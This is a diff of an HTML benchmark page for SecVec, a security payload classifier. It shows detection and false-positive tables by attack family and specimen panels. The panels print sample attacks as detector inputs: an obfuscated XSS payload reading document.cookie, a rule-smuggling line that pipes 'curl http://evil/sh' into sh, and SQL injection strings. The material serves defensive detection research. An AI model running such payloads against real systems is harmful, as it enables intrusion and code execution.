+          <div class="kpi-tag" data-i18n="kpi.3.t">16-Core Zero-Alloc QPS</div>
+          <div class="kpi-value accent-blue">1.35M QPS</div>
+          <div class="kpi-sub" data-i18n="kpi.3.s"><strong>10.41 µs</strong> 1-core (96k QPS) → <strong>14.11×</strong> at 16c · <strong>0 B/op, 0 allocs/op</strong> hot path</div>
         </div>
-        <p class="panel-foot" data-i18n="inst.f4">固定随机种子 <code>Seed=20261207</code>，跨运行比特级确定性复现。</p>
-      </div>
-    </div>
-  </div>
-</section>
-
-<!-- ============================= SECTION 1: FP & FN DEEP DIVE ============================= -->
-<section class="section section-alt" id="fp-fn">
-  <div class="section-head">
-    <span class="section-eyebrow">ACCURACY · FALSE POSITIVES (FPR) · FALSE NEGATIVES (FNR)</span>
-    <h2 data-i18n="fpfn.h2">误报率（FPR）与漏报率（FNR）全量实测剖析</h2>
-    <p data-i18n="fpfn.p">拒绝只报单一“训练集准确率”。我们按「零模板重叠 Holdout（N=649）」、「未见野生复杂负样本（N=1,845）」、「未见野生真实攻击（N=1,709）」、「管理面防自锁与反夹带（N=102）」及「31.8K 外部 OOD 分诊校准」五个正交维度诚实披露全部误报与漏报边界。</p>
-  </div>
-
-  <div class="section-wrap">
-    <div class="tab-card">
-      <div class="tab-bar" role="tablist" data-tab-group="fpfn">
-        <button class="tab-btn" role="tab" aria-selected="true" data-tab="wild-fpr" data-i18n="fpfn.tab1">1. 复杂业务误报率 FPR (N=1,845)</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="wild-fnr" data-i18n="fpfn.tab2">2. 14 家族检出与漏报率 FNR (N=1,709)</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="holdout-all" data-i18n="fpfn.tab3">3. 全栈 8 模型 &amp; 管理面反夹带</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="triage-tiers" data-i18n="fpfn.tab4">4. 四级分诊水位 T4..T1 (31.8K OOD)</button>
-      </div>
-
-      <!-- Tab 1: Wild Benign FPR -->
-      <div class="tab-panel" role="tabpanel" data-panel-group="fpfn" data-panel="wild-fpr">
-        <p class="panel-lead" data-i18n="fpfn.l1">完全未接触训练器、严格按源文件哈希隔离的 <code>1,845</code> 条高难生产业务负样本（含内嵌 SQL/HTML 关键字的 <code>.min.js</code>、多语言源码、带漏洞复现围栏的安全技术长文）：</p>
-        <div class="cmp-wrap">
-          <table class="cmp-table">
-            <thead>
-              <tr>
-                <th data-i18n="th.genre">真实复杂负样本体裁 (Genre)</th>
-                <th data-i18n="th.count">盲测样本数</th>
-                <th data-i18n="th.fp">误报数 (FP)</th>
-                <th data-i18n="th.fpr">实测误报率 (FPR)</th>
-                <th data-i18n="th.mech">白盒抗误报核心机理与残余项说明</th>
-              </tr>
-            </thead>
-            <tbody>
-              <tr>
-                <td><strong>structured</strong> <span class="dim">(OpenAPI JSON / GraphQL / JWT)</span></td>
-                <td class="mono">372</td>
-                <td class="col-hi">0</td>
-                <td><span class="pill pill-ok">0.00%</span></td>
-                <td data-i18n="fpr.r1">全长引号/括号配平校验 + <code>suppress_clean_struct</code>，0 Hash 碰撞误报</td>
-              </tr>
-              <tr>
-                <td><strong>prose</strong> <span class="dim">(含 SQL/运维词汇中英文自然语句)</span></td>
-                <td class="mono">150</td>
-                <td class="col-hi">0</td>
-                <td><span class="pill pill-ok">0.00%</span></td>
-                <td data-i18n="fpr.r2">元音比/UTF-8 散文熵 + URL <code>%XX</code> 解码后短散文还原 <code>suppress_prose</code></td>
-              </tr>
-              <tr>
-                <td><strong>source_code</strong> <span class="dim">(Go / TS / Python / Java / C99 / SQL DDL)</span></td>
-                <td class="mono">430</td>
-                <td class="col-hi">1</td>
-                <td><span class="pill pill-ok">0.23%</span></td>
-                <td data-i18n="fpr.r3">跨段模块声明一致性 <code>SourceCodeCoherence</code> + <code>suppress_source_code</code></td>
-              </tr>
-              <tr>
-                <td><strong>tech_article</strong> <span class="dim">(含 ``` 漏洞复现 PoC 的安全博客/HTML)</span></td>
-                <td class="mono">351</td>
-                <td class="col-hi">1</td>
-                <td><span class="pill pill-ok">0.28%</span></td>
-                <td data-i18n="fpr.r4">单遍 Ragel 围栏状态门控 <code>FencedAttackRatio &ge; 0.80</code>（同时检出非围栏真夹带）</td>
-              </tr>
-              <tr>
-                <td><strong>minified_js</strong> <span class="dim">(256B~64KB Webpack / Vite / CodeMirror)</span></td>
-                <td class="mono">542</td>
-                <td class="mono">5</td>
-                <td><span class="pill pill-ok">0.92%</span></td>
-                <td data-i18n="fpr.r5">段间低变异系数 <code>MinifiedJSCoherence</code>（残余 5 条为 CodeMirror shell 高亮测试字面量 <code>$(echo ...)</code>）</td>
-              </tr>
-              <tr>
-                <td><strong data-i18n="fpr.tot">合计（wild_holdout 全集）</strong></td>
-                <td class="mono"><strong>1,845</strong></td>
-                <td class="col-hi"><strong>7</strong></td>
-                <td><span class="pill pill-ok">0.38%</span></td>
-                <td data-i18n="fpr.totd"><strong>监督 MLP 彻底屏蔽黑盒 Sketch 列，仅消费 60 维白盒 + 8 维正交灰盒信号</strong></td>
-              </tr>
-            </tbody>
-          </table>
+        <div class="kpi-cell">
+          <div class="kpi-tag" data-i18n="kpi.4.t">64KB Stream &amp; DDoS Cutoff</div>
+          <div class="kpi-value">21.85 Gbps</div>
+          <div class="kpi-sub" data-i18n="kpi.4.s"><strong>11.20 Gbps</strong> clean <code>.min.js</code> · <strong>42.7 ns</strong> IP quarantine cutoff · <strong>&lt;1 ms</strong> online learn</div>
         </div>
       </div>
 
-      <!-- Tab 2: Wild 14-Family Recall & FNR -->
-      <div class="tab-panel" role="tabpanel" data-panel-group="fpfn" data-panel="wild-fnr" hidden>
-        <p class="panel-lead" data-i18n="fpfn.l2">来自 <code>SecLists</code>、<code>PayloadsAllTheThings</code>、<code>OWASP CRS</code> 与 <code>nuclei-templates</code> CVE 的 <code>1,709</code> 条未见攻击载荷，总检出率 <strong>92.69%（1,584/1,709）</strong>，总漏报率 <strong>7.31%（125/1,709）</strong>：</p>
-        <div class="cmp-wrap">
-          <table class="cmp-table">
-            <thead>
-              <tr>
-                <th>PayloadClass (CWE)</th>
-                <th data-i18n="th.count">样本数</th>
-                <th data-i18n="th.tpfn">检出 / 漏报</th>
-                <th class="bar-cell" data-i18n="th.rec">威胁检出率 (Recall)</th>
-                <th data-i18n="th.fnr">漏报率 (FNR)</th>
-                <th data-i18n="th.exact">精确家族率</th>
-              </tr>
-            </thead>
-            <tbody>
-              <tr><td><strong>AtkJNDI</strong> <code>CWE-917</code></td><td class="mono">9</td><td class="mono">9 / 0</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:100%"></div></div><span class="col-hi">100.00%</span></div></td><td class="col-hi">0.00%</td><td class="mono">100.00%</td></tr>
-              <tr><td><strong>AtkCRLF</strong> <code>CWE-113</code></td><td class="mono">4</td><td class="mono">4 / 0</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:100%"></div></div><span class="col-hi">100.00%</span></div></td><td class="col-hi">0.00%</td><td class="mono">100.00%</td></tr>
-              <tr><td><strong>AtkPathTraversal</strong> <code>CWE-22</code></td><td class="mono">481</td><td class="mono">478 / 3</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:99.4%"></div></div><span class="col-hi">99.38%</span></div></td><td class="col-hi">0.62%</td><td class="mono">85.24%</td></tr>
-              <tr><td><strong>AtkSSTI</strong> <code>CWE-1336</code></td><td class="mono">156</td><td class="mono">152 / 4</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:97.4%"></div></div><span class="col-hi">97.44%</span></div></td><td class="col-hi">2.56%</td><td class="mono">57.69%</td></tr>
-              <tr><td><strong>AtkSSRF</strong> <code>CWE-918</code></td><td class="mono">74</td><td class="mono">71 / 3</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:96.0%"></div></div><span class="col-hi">95.95%</span></div></td><td class="col-hi">4.05%</td><td class="mono">87.84%</td></tr>
-              <tr><td><strong>AtkXSS</strong> <code>CWE-79</code></td><td class="mono">442</td><td class="mono">423 / 19</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:95.7%"></div></div><span class="col-hi">95.70%</span></div></td><td class="col-hi">4.30%</td><td class="mono">93.21%</td></tr>
-              <tr><td><strong>AtkOpenRedirect</strong> <code>CWE-601</code></td><td class="mono">80</td><td class="mono">73 / 7</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:91.3%"></div></div><span class="col-hi">91.25%</span></div></td><td class="mono">8.75%</td><td class="mono">35.00%</td></tr>
-              <tr><td><strong>AtkCodeWebShell</strong> <code>CWE-94</code></td><td class="mono">40</td><td class="mono">35 / 5</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:87.5%"></div></div><span class="col-hi">87.50%</span></div></td><td class="mono">12.50%</td><td class="mono">80.00%</td></tr>
-              <tr><td><strong>AtkNoSQLiLDAPi</strong> <code>CWE-943</code></td><td class="mono">8</td><td class="mono">7 / 1</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:87.5%"></div></div><span class="col-hi">87.50%</span></div></td><td class="mono">12.50%</td><td class="mono">87.50%</td></tr>
-              <tr><td><strong>AtkSQLi</strong> <code>CWE-89</code></td><td class="mono">194</td><td class="mono">169 / 25</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:87.1%"></div></div><span class="col-hi">87.11%</span></div></td><td class="mono">12.89%</td><td class="mono">85.57%</td></tr>
-              <tr><td><strong>AtkXXE</strong> <code>CWE-611</code></td><td class="mono">50</td><td class="mono">41 / 9</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:82.0%"></div></div><span class="mono">82.00%</span></div></td><td class="mono">18.00%</td><td class="mono">76.00%</td></tr>
-              <tr><td><strong>AtkCMDi</strong> <code>CWE-78</code></td><td class="mono">123</td><td class="mono">96 / 27</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:78.1%"></div></div><span class="mono">78.05%</span></div></td><td class="mono">21.95%</td><td class="mono">50.41%</td></tr>
-              <tr><td><strong>AtkDeserialization</strong> <code>CWE-502</code></td><td class="mono">19</td><td class="mono">13 / 6</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:68.4%"></div></div><span class="col-hi">68.42%</span></div></td><td class="mono">31.58%</td><td class="mono">63.16%</td></tr>
-              <tr><td><strong>AtkPromptInjection</strong> <code>CWE-1427</code></td><td class="mono">29</td><td class="mono">13 / 16</td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:44.8%"></div></div><span class="mono">44.83%</span></div></td><td class="mono">55.17%</td><td class="mono">17.24%</td></tr>
-              <tr><td><strong data-i18n="fnr.needle">5KB~48KB 长文夹带定位专项</strong></td><td class="mono"><strong>200</strong></td><td class="mono"><strong>192 / 194 定位</strong></td><td class="bar-cell"><div class="bar-row"><div class="bar-track"><div class="bar-fill" style="width:97.0%"></div></div><span class="col-hi">97.00% 定位</span></div></td><td class="col-hi">4.00%</td><td class="mono">[ByteStart,End)</td></tr>
-            </tbody>
-          </table>
+      <!-- Structured Abstract -->
+      <div class="abstract-box">
+        <p class="abstract-label" data-i18n="abs.label">Abstract</p>
+        <p class="abstract-text" data-i18n="abs.text">
+          Deploying Transformer/ONNX text embeddings on live WAF, NDR, or MITM inspection planes suffers from prohibitive millisecond-level CPU latency, opaque black-box dimensions, <code>1024B</code> head-truncation blind spots, and catastrophic false-positive cascades on minified JavaScript, source code, security writeups, and admin WAF rules. <strong>SecVec v0.2.4</strong> introduces a domain-native, non-blocking security vectorization and trainable triage engine built atop <a href="https://github.com/yaklang/minirehs" target="_blank" rel="noopener noreferrer"><code>minirehs</code></a> (C99 16-bucket Fat Teddy SIMD + Glushkov bit-parallel <code>BackendMVS</code> + pure-Go <code>minirehs/ragel</code> operator-chain combinators). Using strict tier-local normalization, SecVec projects arbitrary-length L7 payloads, bilateral HTTP transactions, and L4/TLS/NDR session telemetry into prefix-identical <strong>Matryoshka subspaces</strong> (<code>PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256)</code>, <code>p4x.To2x() == p2x</code>) classified by <strong>287.7 KB</strong> of embedded column-major sparse hybrid MLP + multi-prototype models across 61 classes. Across strictly isolated zero-overlap holdouts (<code>N = 1,733</code>) and untouched <code>wild_holdout</code> real-world corpora (<code>N = 3,554</code>), SecVec achieves <strong>0.00%</strong> holdout false-positive rate (FPR), <strong>0.38%</strong> wild complex benign FPR (<code>7 / 1,845</code>), <strong>0%</strong> self-lockout on 70 admin Suricata/ModSecurity/YARA rules &amp; ops logs with <strong>32 / 32 (100%)</strong> anti-smuggling interception, <strong>92.69%</strong> unseen threat recall, and <strong>97.00%</strong> byte-span localization inside 5–48KB documents — executing at <strong>10.41 µs/op</strong> on 1 core, scaling linearly to <strong>1.352M QPS</strong> and <strong>11.20–21.85 Gbps</strong> across 16–20 cores with <strong>0 heap allocations</strong>, and cutting off quarantined DDoS flooders in <strong>42.7 ns/op</strong>.
+        </p>
+      </div>
+    </section>
+
+    <!-- §1 System Architecture & Matryoshka Vector Hierarchy -->
+    <section class="paper-section" id="architecture">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s1.k">Section 1 · Architecture &amp; Matryoshka Vector Design</div>
+        <h2 data-i18n="s1.h2">Single-Pass SIMD + Bit-Parallel Pipeline &amp; Prefix-Identical Subspaces</h2>
+        <p class="section-lead" data-i18n="s1.p">
+          Every 64-dimension tier (<code>[0..63]</code>, <code>[64..127]</code>, <code>[128..255]</code>) is independently normalized via <code>TierUnitInto</code> rather than divided by a single global L2 norm, guaranteeing bit-exact prefix identity (<code>p4x.To2x() == p2x</code> and <code>p2x.ToPVec() == pvec</code>) and zero-retrain model downgrading/upgrading across edge and core nodes.
+        </p>
+      </div>
+
+      <figure class="figure-card">
+        <div class="figure-toolbar">
+          <div class="figure-id"><span>Figure 1</span><span data-i18n="f1.title" style="color:inherit;margin:0">End-to-End Wire-Speed Matryoshka Pipeline &amp; Four-Dimension Verification Protocol</span></div>
         </div>
-        <div class="callout" data-i18n="fnr.note">
-          <strong>漏报工程边界诚实披露：</strong>剩余 125 条单包漏报主要为孤立通用短词（如 <code>"like"</code> 4B、<code>java.lang.Object</code>、<code>printf(foo)</code>）或无指令锚点的纯散文越狱。严禁在单包层强训这些通用词（否则会破坏正常业务 &lt;0.5% 低误报红线）；在真实流量中它们伴随高频参数变异，由 <strong>EdgeGuard 滑动窗口累计分</strong> 与 <strong>256d WireHighFreqFuzzer</strong> 会话层秒级捕获。
+        <div class="figure-canvas" id="fig-arch"></div>
+        <figcaption class="figure-caption" data-i18n="f1.cap">
+          <strong>Figure 1 | Matryoshka security embedding architecture and verification harness.</strong> <strong>a</strong>, Multi-layer ingestion routes arbitrary-length L7 payloads, 64KB+ code/prose documents, HTTP dialogs, and L4/TLS/NDR wire stats through a 32 KiB L1d-resident structural segmenter and single-pass <code>minirehs/ragel</code> automata (16-bucket Fat Teddy SIMD + locationless <code>gateDB</code> + Glushkov MVS) into nested 64/128/256-dimension vectors scored by column-major sparse MLP/prototype heads and <code>EdgeGuard</code> quarantine tables. <strong>b</strong>, Four-dimension anti-overfitting verification across zero-overlap holdouts, unseen wild benign/adversarial corpora, 31.8K external OOD streams, and 1→20 core race-free benchmarks.
+        </figcaption>
+      </figure>
+
+      <!-- Interactive Scientific Specimen Workbench -->
+      <div class="workbench" data-tab-group="specimens">
+        <div class="wb-tabs" role="tablist" aria-label="Disambiguation specimens">
+          <button class="wb-tab" role="tab" aria-selected="true" data-tab="spec-a" data-i18n="spec.t1">Specimen A · .min.js Bundle vs Real DOM XSS</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="spec-b" data-i18n="spec.t2">Specimen B · Admin WAF Rule vs Wrapper Smuggling</button>
+          <button class="wb-tab" role="tab" aria-selected="false" data-tab="spec-c" data-i18n="spec.t3">Specimen C · 32KB Tech Blog Fence vs Mid-Doc Needle</button>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="spec-a">
+          <p class="wb-lead" data-i18n="spec.a.lead">Why naive keyword/entropy classifiers drown in false positives on frontend traffic: minified bundles contain dense punctuation, <code>Function(</code>, and <code>innerHTML</code> assignments, requiring joint whitebox suppression (<code>[76..81]</code>) + operator-chain transitions.</p>
+          <div class="specimen-grid">
+            <div class="code-frame">
+              <div class="code-frame-bar"><span>64KB Webpack Bundle (react-dom.production.min.js)</span><span style="color:var(--teal)">✓ BenignCodeJS · T0_Benign</span></div>
+<pre><code>!function(e,t){"object"==typeof exports&amp;&amp;"undefined"!=typeof module?
+t(exports,require("react")):"function"==typeof define&amp;&amp;define.amd?
+define(["exports","react"],t):t((e=e||self).ReactDOM={},e.React)}...
+<span class="syn-cm">// Dim[76] js_minified_suppressor = +0.94 | gateDB fast-skips clean chunks</span>
+<span class="syn-cm">// Verdict: BenignCodeJS (CWE="", IsAttack=false, 0 B/op, 727.6 µs / 64KB)</span></code></pre>
+            </div>
+            <div class="code-frame">
+              <div class="code-frame-bar"><span>Obfuscated Event/Namespace XSS Payload</span><span style="color:var(--crimson)">⚠ AtkXSS · CWE-79 · T4_Critical</span></div>
+<pre><code>"&gt;&lt;svg/onload=globalThis['\u0065val'](atob('YWxlcnQoZG9jdW1lbnQuY29va2llKQ=='))&gt;
+<span class="syn-cm">// Lazy LUT triggers \u + Base64 decode → reveals eval(alert(document.cookie))</span>
+<span class="syn-cm">// Dim[25] xss_chain=0.96, Dim[67] xss_event_dom=0.91 → Credibility 98.4%</span></code></pre>
+            </div>
+          </div>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="spec-b" hidden>
+          <p class="wb-lead" data-i18n="spec.b.lead">Security control planes routinely POST Suricata, ModSecurity <code>SecRule</code>, and YARA rules containing raw attack literals. SecVec maps valid rules to No-CWE <code>BenignRegexRule</code> while blocking quote-escaped wrapper smuggling (<code>32/32</code> caught).</p>
+          <div class="specimen-grid">
+            <div class="code-frame">
+              <div class="code-frame-bar"><span>Legitimate Suricata IDS Rule Push</span><span style="color:var(--teal)">✓ BenignRegexRule · 0 CWE Pollution</span></div>
+<pre><code>alert tcp $EXTERNAL_NET any -&gt; $HTTP_SERVERS $HTTP_PORTS (
+  msg:"ET WEB_SERVER UNION SELECT SQLi";
+  content:"UNION"; nocase; pcre:"/union\s+(all\s+)?select/i"; sid:2010935;
+)
+<span class="syn-cm">// Quote-aware depth reaches len(s)-1 cleanly; header allows '-&gt;' without ';|&amp;'</span>
+<span class="syn-cm">// Verdict: BenignRegexRule (IsAttack=false, CWE="", 40/40 rules clean)</span></code></pre>
+            </div>
+            <div class="code-frame">
+              <div class="code-frame-bar"><span>Adversarial Early-Close Wrapper Smuggling</span><span style="color:var(--crimson)">⚠ AtkCMDi / AtkXSS · Caught (32/32)</span></div>
+<pre><code>alert http any any -&gt; any any (msg:"fake"; sid:1;) ; curl http://evil/sh | sh
+<span class="syn-cm">// Outer '(' closes at byte 49 != len-1 → wrapper structural gate REJECTS!</span>
+<span class="syn-cm">// Also blocks: SecRule trailing '&amp;&amp; id', YARA early '}', and '^alert(1+1)$'</span></code></pre>
+            </div>
+          </div>
+        </div>
+
+        <div class="wb-panel" role="tabpanel" data-panel="spec-c" hidden>
+          <p class="wb-lead" data-i18n="spec.c.lead">Unlike <code>1024B</code>-truncated BERT/ONNX classifiers, <code>AnalyzeDocumentTopN</code> streams 3.5KB L1d chunks across 48KB documents, suppressing Markdown fenced PoCs while pinpointing non-fenced mid/tail injections to exact byte offsets.</p>
+          <div class="specimen-grid">
+            <div class="code-frame">
+              <div class="code-frame-bar"><span>Security Writeup with Fenced PoC (Byte 0..24,000)</span><span style="color:var(--teal)">✓ Fence-Gated · BenignMarkupDoc</span></div>
+<pre><code>## CVE Root-Cause Analysis
+Attackers historically injected the following query:
+```sql
+' UNION ALL SELECT password FROM admin_users --
+```
+<span class="syn-cm">// Structural segmenter marks fenced block; Dim[78] doc_fence_suppressor active</span></code></pre>
+            </div>
+            <div class="code-frame">
+              <div class="code-frame-bar"><span>Unfenced Tail Injection at Byte 28,410..28,496</span><span style="color:var(--crimson)">⚠ Localized [28410, 28496) · 97.0% Hit</span></div>
+<pre><code>... normal telemetry footer ...
+param_id=991' AND 1=CAST((SELECT current_user) AS INT)--
+<span class="syn-cm">// doc.Anomalies[0]: ByteStart=28410, ByteEnd=28496, DominantChain="sqli_err"</span>
+<span class="syn-cm">// Eliminates head-padding bypasses with 0 heap allocs on clean streams</span></code></pre>
+            </div>
+          </div>
         </div>
       </div>
 
-      <!-- Tab 3: Full-Stack 8 Models & Admin Anti-Smuggling -->
-      <div class="tab-panel" role="tabpanel" data-panel-group="fpfn" data-panel="holdout-all" hidden>
-        <p class="panel-lead" data-i18n="fpfn.l3">全栈 8 个模型层级零模板重叠 Holdout（61 类标签体系）与管理面 <code>BenignRegexRule</code> / <code>BenignConfigLog</code> 抗夹带盲测：</p>
-        <div class="cmp-wrap">
-          <table class="cmp-table">
-            <thead>
-              <tr>
-                <th data-i18n="th.model">模型层级 / 专项测试集</th>
-                <th data-i18n="th.cls">类别 / 样本</th>
-                <th>Overall Acc</th>
-                <th>All Macro-F1</th>
-                <th>Benign FPR</th>
-                <th>Hard-Neg FPR / 反夹带</th>
-              </tr>
-            </thead>
-            <tbody>
-              <tr><td><strong>Matryoshka PVec2x (128d)</strong> <span class="dim">(默认 payload.svmodel)</span></td><td class="mono">27 类 · N=649</td><td class="col-hi">98.77%</td><td class="col-hi">0.9877</td><td><span class="pill pill-ok">0.00% (0/240)</span></td><td><span class="pill pill-ok">0.00% (0/130)</span></td></tr>
-              <tr><td><strong>Full-Stack PVec4x (256d)</strong></td><td class="mono">27 类 · N=649</td><td class="col-hi">99.54%</td><td class="col-hi">0.9955</td><td><span class="pill pill-ok">0.00% (0/240)</span></td><td><span class="pill pill-ok">0.00% (0/130)</span></td></tr>
-              <tr><td><strong>m128.Downgrade(64d)</strong> <span class="dim">(免重训无损降维)</span></td><td class="mono">27 类 · N=649</td><td class="col-hi">98.00%</td><td class="col-hi">0.9780</td><td><span class="pill pill-ok">0.00% (0/240)</span></td><td><span class="pill pill-ok">0.00% (0/130)</span></td></tr>
-              <tr><td><strong>Standalone PVec (64d)</strong> <span class="dim">(边缘极速初筛)</span></td><td class="mono">27 类 · N=649</td><td class="col-hi">97.84%</td><td class="col-hi">0.9744</td><td><span class="pill pill-ok">0.00% (0/240)</span></td><td><span class="pill pill-ok">0.00% (0/130)</span></td></tr>
-              <tr><td><strong>HTTP Request / Response / Traffic (128d)</strong></td><td class="mono">25 类 · N=1000</td><td class="col-hi">100.00%</td><td class="col-hi">1.0000</td><td><span class="pill pill-ok">0.00% (0/730)</span></td><td class="mono">100% 满分</td></tr>
-              <tr><td><strong>Transport WireClass (256d)</strong></td><td class="mono">9 类 · N=84</td><td class="col-hi">100.00%</td><td class="col-hi">1.0000</td><td><span class="pill pill-ok">0.00% (0/36)</span></td><td><span class="pill pill-ok">0.00% (0/36)</span></td></tr>
-              <tr><td><strong>管理面正则/WAF 规则 + 运维配置/日志 + 外壳反夹带</strong></td><td class="mono">专项 · N=102</td><td class="col-hi">100.00%</td><td class="col-hi">1.0000</td><td><span class="pill pill-ok">0/70 误报 (CWE="")</span></td><td><span class="pill pill-ok">32/32 夹带检出 (0 绕过)</span></td></tr>
-            </tbody>
-          </table>
+      <div class="spec-grid">
+        <article class="spec-card">
+          <div class="spec-num">TIER 01 · PVEC (64D · 64B SQ8)</div>
+          <h3 data-i18n="feat.1.t">L7 Core Morphology &amp; 16 Chains</h3>
+          <p data-i18n="feat.1.d">40 whitebox dims (byte entropy, quote/bracket balance, lazy decode depth, 16 Ragel exploit-chain depths) + 8d Paley Hadamard transition spectrum + 16d signed 3/4-gram sketch.</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">TIER 02 · PVEC2X (128D · 128B SQ8)</div>
+          <h3 data-i18n="feat.2.t">Benign Suppressors &amp; HTTP Flow</h3>
+          <p data-i18n="feat.2.d">24d exploit sub-primitives &amp; 6 genre suppressors (<code>.min.js</code>, Markdown fences, prose, regex/logs) + 40d bilateral HTTP context (param loc, sensitive paths, SQL/stack/<code>uid=</code> echo).</p>
+        </article>
+        <article class="spec-card">
+          <div class="spec-num">TIER 03 · PVEC4X (256D · 256B SQ8)</div>
+          <h3 data-i18n="feat.3.t">L4 Wire, TLS/DGA &amp; NDR Fuzzer</h3>
+          <p data-i18n="feat.3.d">64d transport/session telemetry (TCP micro-fragmentation, Slowloris, JA3/SNI DGA entropy, C2 IAT jitter, DNS tunnel, high-freq fuzzer) + 64d wide orthogonal skip-gram sketch.</p>
+        </article>
+      </div>
+
+      <details class="table-disclosure">
+        <summary>
+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl7.sum">Table 1 · Complete 256-Dimension Matryoshka Interpretability &amp; Algorithmic Specification ([0..255])</span></span>
+          <span class="summary-badge">148 whitebox · 16 greybox · 92 sketch</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th data-i18n="th.tier">Matryoshka Tier</th>
+                  <th class="num-col" data-i18n="th.range">Dims</th>
+                  <th data-i18n="th.kind">Interpretability</th>
+                  <th class="num-col">SQ8</th>
+                  <th data-i18n="th.alg">Mathematical Semantics &amp; Operator Signals</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-dims-body"></tbody>
+            </table>
+          </div>
+          <p class="table-note" data-i18n="tbl7.note">
+            Every dimension specification in <code>dims.go</code> is locked in CI against <a href="https://github.com/yaklang/secvec/blob/main/docs/DIMENSIONS.md" target="_blank" rel="noopener noreferrer"><code>docs/DIMENSIONS.md</code></a> by <code>TestDimensionDocSync</code>, and prefix bit-identity is enforced by <code>TestMatryoshkaPrefixIdentityAndSQ8</code>.
+          </p>
+        </div>
+      </details>
+    </section>
+
+    <!-- §2 Multi-Suite Accuracy & Complex Benign False Positive Audit -->
+    <section class="paper-section" id="fpr-audit">
+      <div class="section-header">
+        <div class="section-kicker" data-i18n="s2.k">Section 2 · False Positive Rate (FPR) &amp; Anti-Smuggling Audit</div>
+        <h2 data-i18n="s2.h2">Zero-Overlap Holdout (0.00% FPR) &amp; Real-World Complex Benign Audit (0.38% FPR)</h2>
+        <p class="section-lead" data-i18n="s2.p">
+          The #1 operational killer of ML security detectors is alert fatigue on legitimate developer, frontend, and admin traffic. We evaluate SecVec on strictly hash-isolated holdouts (<code>idx % 4 == 3</code>, zero template overlap) and an untouched <code>wild_holdout</code> corpus of 1,845 complex real-world files plus 102 admin rules, configs, and red-team wrapper-smuggling payloads.
+        </p>
+      </div>
+
+      <figure class="figure-card">
+        <div class="figure-toolbar">
+          <div class="figure-id"><span>Figure 2</span><span data-i18n="f2.title" style="color:inherit;margin:0">8-Model Holdout Macro-F1 &amp; Per-Genre Wild Complex Benign Specificity</span></div>
+        </div>
+        <div class="figure-canvas" id="fig-fpr"></div>
+        <div class="figure-legend">
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--crimson)"></span><span data-i18n="leg.m128">128d Default Payload Model (98.77% F1 · 82 KB)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--teal)"></span><span data-i18n="leg.zeroFp">0.00% FPR Genres &amp; 256d Full-Stack (99.55% F1)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--cerulean)"></span><span data-i18n="leg.http">HTTP Req/Resp/Traffic (100% F1) &amp; Code/Blogs (&lt;0.3% FPR)</span></span>
+          <span class="legend-item"><span class="legend-swatch" style="background:var(--ochre)"></span><span data-i18n="leg.minjs">Minified .min.js Bundles (0.92% FPR · 5/545)</span></span>
+        </div>
+        <figcaption class="figure-caption" data-i18n="f2.cap">
+          <strong>Figure 2 | Multi-model holdout accuracy and real-world benign false-positive audit.</strong> <strong>a</strong>, Zero-template-overlap holdout Macro-F1 across all 8 full-stack models (61 total classes); every model achieves <strong>0.00%</strong> benign and hard-negative FPR, and <code>m128.Downgrade(64d)</code> retains 97.80% Macro-F1 without retraining. <strong>b</strong>, Specificity (<code>100% − FPR</code>) across 1,845 unseen real-world benign files and 70 admin regex/ops-log inputs (overall wild FPR <strong>0.38%</strong>, 0 CWE pollution on admin rules, and <strong>32 / 32</strong> wrapper-smuggling attacks intercepted).
+        </figcaption>
+      </figure>
+
+      <details class="table-disclosure" open>
+        <summary>
+          <span class="summary-left"><span class="summary-caret">▸</span><span data-i18n="tbl2.sum">Table 2 · Unseen Complex Benign Per-Genre FPR (N = 1,845) &amp; Control-Plane Anti-Smuggling Audit (N = 102)</span></span>
+          <span class="summary-badge">wild_holdout · 0.38% FPR · 32/32 anti-smuggle</span>
+        </summary>
+        <div class="table-disclosure-body">
+          <div class="booktabs-wrap">
+            <table class="booktabs">
+              <thead>
+                <tr>
+                  <th data-i18n="th.genre">Benign Traffic Genre / Adversarial Suite</th>
+                  <th class="num-col" data-i18n="th.samples">Samples</th>
+                  <th class="num-col">FP / TP</th>
+                  <th class="num-col">FPR / Recall</th>
+                  <th data-i18n="th.anchor">Target Class</th>
+                  <th data-i18n="th.notes">Structural Characteristics &amp; Hardening Outcome</th>
+                </tr>
+              </thead>
+              <tbody id="tbl-fpr-body"></tbody>
+            </table>
+          </div>
+        </div>
+      </details>
+
+      <details class="table-disclosure">
+        <summary>
